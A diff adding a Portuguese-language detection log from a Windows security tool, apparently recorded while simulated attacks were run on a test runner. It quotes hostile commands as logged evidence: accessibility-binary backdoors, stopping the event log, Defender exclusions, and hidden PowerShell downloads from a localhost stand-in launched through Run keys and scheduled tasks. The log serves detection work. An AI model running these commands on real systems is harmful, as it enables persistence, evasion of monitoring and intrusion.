@@ -1,0 +1,50 @@
+total 49
+2026-12-28T12:28:31.4098926+00:00 | R48 | Regra | Critico | Avisou |  | Exclusão nova no antivírus Defender: pasta ou arquivo 'C:\'. O Defender deixa de olhar isso.
+2026-12-28T12:28:15.5948843+00:00 | R51 | Regra | Critico | Religou |  | Comando para parar o registro de eventos do Windows (usuário runnervm4wwbs\runneradmin). Comando: C:\Windows\system32\net1 stop eventlog /y Já foi religado.
+2026-12-28T12:28:13.3897839+00:00 | R51 | Regra | Critico | Religou |  | Comando para parar o registro de eventos do Windows (usuário runnervm4wwbs\runneradmin). Comando: "C:\Windows\system32\net.exe" stop eventlog /y Já foi religado.
+2026-12-28T12:26:06.4363102+00:00 | R46 | Regra | Critico | Desfez a troca |  | A tela de login foi adulterada: o sethc.exe abre 'cmd.exe'. Assim alguém abre um programa como SYSTEM sem digitar senha. A troca foi desfeita; se foi a sua equipe, use Desfazer na aba Correções.
+2026-12-28T12:26:06.2644254+00:00 | R45 | Regra | Critico | Avisou |  | Gatilho novo e escondido no WMI: 'mdc'. Ele roda: cmd.exe /c echo teste Alguns programas de gestão usam isso; se ninguém da equipe conhece, trate como invasão.
+2026-12-28T12:25:59.5200574+00:00 | R0 | Ação | Info | Desfez |  | Item de inicialização retirado desfeito: Debugger.
+2026-12-28T12:25:59.4862037+00:00 | R0 | Ação | Info | Desfez |  | Item de inicialização retirado desfeito: Mau.
+2026-12-28T12:25:59.3924709+00:00 | R0 | Ação | Info | Desfez |  | Item de inicialização retirado desfeito: TarefaMa.
+2026-12-28T12:25:06.3982230+00:00 | R46 | Regra | Critico | Mandou repor o original |  | A tela de login foi adulterada: o utilman.exe é o cmd.exe com outro nome. Assim alguém abre um programa como SYSTEM sem digitar senha. Se este aviso voltar amanhã, o Windows não conseguiu repor o arquivo e precisa de reparo. O Windows está repondo o arquivo original.
+2026-12-28T12:25:06.3669863+00:00 | R46 | Regra | Critico | Avisou |  | A tela de login foi adulterada: o sethc.exe abre 'cmd.exe'. Assim alguém abre um programa como SYSTEM sem digitar senha.
+2026-12-28T12:25:06.3357310+00:00 | R46 | Regra | Critico | Desfez a troca |  | A tela de login foi adulterada: o sethc.exe abre 'cmd.exe'. Assim alguém abre um programa como SYSTEM sem digitar senha. A troca foi desfeita; se foi a sua equipe, use Desfazer na aba Correções.
+2026-12-28T12:25:06.1635858+00:00 | R43 | Regra | Alerta | Retirou |  | Programa suspeito passou a iniciar com o Windows: 'Mau', que baixa um programa da internet. Comando: powershell -w hidden -c "iwr http://127.0.0.1:9/a.ps1 -OutFile C:\md\a.ps1" Onde: HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run. Foi retirado; para devolver, use Desfazer na aba Correções.
+2026-12-28T12:24:34.9921993+00:00 | R50 | Regra | Critico | Pausou o programa |  | O winword abriu o cmd.exe, jeito comum de um documento infectado agir (usuário runnervm4wwbs\runneradmin). Comando: "cmd.exe" /c ping -n 40 127.0.0.1 O programa foi pausado; para liberar, use Desfazer na aba Correções.
+2026-12-28T12:24:31.9208574+00:00 | R49 | Regra | Alerta | Pausou o programa |  | O rundll32.exe, um programa do Windows, abriu um arquivo de pasta temporária ou de usuário (usuário runnervm4wwbs\runneradmin). Comando: "C:\Windows\system32\rundll32.exe" C:\Users\Public\md\x.dll,Nada  O programa foi pausado; para liberar, use Desfazer na aba Correções.
+2026-12-28T12:24:31.5770913+00:00 | R49 | Regra | Alerta | Avisou |  | O certutil.exe, um programa do Windows, transformou um texto em programa (usuário runnervm4wwbs\runneradmin). Comando: "C:\Windows\system32\certutil.exe" -decode C:\md\x.b64 C:\md\x.out
+2026-12-28T12:24:31.3108862+00:00 | R47 | Regra | Alerta | Só observou |  | Programa de acesso remoto usado pela primeira vez nesta máquina: AnyDesk (usuário runnervm4wwbs\runneradmin). Programa: C:\md\anydesk.exe. Se foi a sua equipe, não precisa fazer nada: este aviso não se repete. Regra em Observar: nada foi bloqueado.
+2026-12-28T12:24:31.2796369+00:00 | R44 | Regra | Alerta | Retirou |  | Tarefa agendada suspeita '\Pasta\TarefaMa', que baixa um programa da internet (usuário runnervm4wwbs\runneradmin). Ela roda: powershell -w hidden -c iwr http://127.0.0.1:9/a.ps1 -OutFile C:\md\b.ps1 Foi retirado; para devolver, use Desfazer na aba Correções.
+2026-12-28T12:23:49.3428458+00:00 | R49 | Configuração | Info | Configuração |  | Regra 49 (Programa do Windows usado para rodar vírus) mudou de Observar para Ativado.
+2026-12-28T12:23:49.3378453+00:00 | R44 | Configuração | Info | Configuração |  | Regra 44 (Tarefa agendada suspeita criada nesta máquina) mudou de Observar para Ativado.
+2026-12-28T12:23:49.3278460+00:00 | R43 | Configuração | Info | Configuração |  | Regra 43 (Programa suspeito iniciando com o Windows) mudou de Observar para Ativado.
+2026-12-28T12:22:08.8343390+00:00 | R51 | Teste | Info | Só registrou |  | Teste da regra 51 pelo painel: detectado. Nenhuma ação foi feita.
+2026-12-28T12:22:08.8233351+00:00 | R39 | Teste | Info | Só registrou |  | Teste da regra 39 pelo painel: detectado. Nenhuma ação foi feita.
+2026-12-28T12:22:08.8083444+00:00 | R33 | Teste | Info | Só registrou |  | Teste da regra 33 pelo painel: detectado. Nenhuma ação foi feita.
+2026-12-28T12:22:08.7993337+00:00 | R32 | Teste | Info | Só registrou |  | Teste da regra 32 pelo painel: detectado. Nenhuma ação foi feita.
+2026-12-28T12:22:08.7873335+00:00 | R19 | Teste | Info | Só registrou |  | Teste da regra 19 pelo painel: detectado. Nenhuma ação foi feita.
+2026-12-28T12:22:08.7783450+00:00 | R18 | Teste | Info | Só registrou |  | Teste da regra 18 pelo painel: detectado. Nenhuma ação foi feita.
+2026-12-28T12:22:08.7663435+00:00 | R12 | Teste | Info | Só registrou |  | Teste da regra 12 pelo painel: detectado. Nenhuma ação foi feita.
+2026-12-28T12:22:08.7573450+00:00 | R11 | Teste | Info | Só registrou |  | Teste da regra 11 pelo painel: detectado. Nenhuma ação foi feita.
+2026-12-28T12:22:05.5037648+00:00 | R48 | Regra | Critico | Avisou |  | Exclusão nova no antivírus Defender: pasta ou arquivo 'D:\'. O Defender deixa de olhar isso.
+2026-12-28T12:21:15.1666766+00:00 | R27 | Mineração | Alerta | Avisou |  | Possível mineração de criptomoeda: provjobd.exe3457679568 (PID 2464) em C:\Users\RUNNER~1\AppData\Local\Temp\provjobd.exe3457679568 - o arquivo tem marcas de minerador (xmrig, randomx, ethash); confira. Só alerta.
+2026-12-28T12:21:07.1930648+00:00 | R48 | Regra | Info | Só registrou |  | Exclusões do Defender que já existiam nesta máquina: D:\.
+2026-12-28T12:20:54.0000000 | R0 | Ação | Info | Fez |  | Proteção atualizada: Proteção atualizada para a versão 0.15.0: monitor em segundo plano (força bruta em tempo real e criptografia em massa) ligado, mantendo a configuração.
+2026-12-28T12:20:55.1159438+00:00 | R0 | Ação | Info | Fez |  | Lista de atacantes: atacantes-mais-dados. Bloqueio preventivo: 270 redes de Mais Dados
+2026-12-28T12:20:54.7609513+00:00 | R0 | Ação | Info | Fez |  | Lista de atacantes: spamhaus-drop-v6. Bloqueio preventivo: 91 redes de The Spamhaus Project - DROPv6 (https://www.spamhaus.org/drop/)
+2026-12-28T12:20:54.1423555+00:00 | R0 | Ação | Info | Fez |  | Lista de atacantes: spamhaus-drop-v4. Bloqueio preventivo: 1766 redes de The Spamhaus Project - DROP (https://www.spamhaus.org/drop/)
+2026-12-28T12:20:47.2826346+00:00 | R0 | Ação | Info | Fez |  | Tarefa agendada: \MaisDetect\Protecao sentinela. Sentinela: monitor contínuo de força bruta e criptografia em massa
+2026-12-28T12:20:46.7096267+00:00 | R0 | Ação | Info | Fez |  | Tarefa agendada: \MaisDetect\Protecao forca bruta. Modo automático de força bruta a cada 5 min
+2026-12-28T12:20:44.5976789+00:00 | R0 | Ação | Info | Desfez |  | Tarefa agendada desfeito: \MaisDetect\Protecao sentinela.
+2026-12-28T12:20:43.9924902+00:00 | R0 | Ação | Info | Desfez |  | Tarefa agendada desfeito: \MaisDetect\Protecao forca bruta.
+2026-12-28T12:20:29.6597130+00:00 | R7 | Configuração | Info | Configuração |  | Regra 7 (WMI) mudou de Ativado para Observar.
+2026-12-28T12:20:25.0000000 | R0 | Ação | Info | Fez |  | Proteção instalada: Proteção automática instalada para 'Teste' (teste), a cada 5 min (sem listas de ameaças, sem vigia de mineração). Rede liberada: 10.99.0.0/24.
+2026-12-28T12:20:24.2951988+00:00 | R32 | Regra | Info | Só registrou |  | O programa hosted-compute-agent falou com o serviço de metadados da cloud, que entrega as credenciais desta máquina. Programa: C:\ProgramData\GitHub\HostedComputeAgent\hosted-compute-agent (PID 5732).
+2026-12-28T12:01:23.0000000 | R0 | Verificação | Alerta | Avisou |  | Novo serviço instalado: Serviço 'Mellanox WinOF-2 Networking Driver': \SystemRoot\System32\drivers\mlx5.sys
+2026-12-28T12:02:08.0000000 | R0 | Verificação | Alerta | Avisou |  | Novo serviço instalado: Serviço 'KslD': system32\drivers\wd\KslD.sys
+2026-12-28T12:02:26.0000000 | R0 | Verificação | Alerta | Avisou |  | Novo serviço instalado: Serviço 'WPD File System driver': \SystemRoot\system32\DRIVERS\WUDFRd.sys
+2026-12-28T12:20:21.5409233+00:00 | R0 | Ação | Info | Fez |  | Tarefa agendada: \MaisDetect\Protecao sentinela. Sentinela: monitor contínuo de força bruta e criptografia em massa
+2026-12-28T12:20:21.1015398+00:00 | R0 | Ação | Info | Fez |  | Arquivos-isca: 6 arquivos-isca. Detecção de ransomware por arquivos-isca
+2026-12-28T12:20:21.0390419+00:00 | R0 | Ação | Info | Fez |  | Correção: LinhaComandoNoEvento. Sem isso não dá para diferenciar "vssadmin list" de "vssadmin delete shadows".
+2026-12-28T12:20:20.9297398+00:00 | R0 | Ação | Info | Fez |  | Tarefa agendada: \MaisDetect\Protecao forca bruta. Modo automático de força bruta a cada 5 min
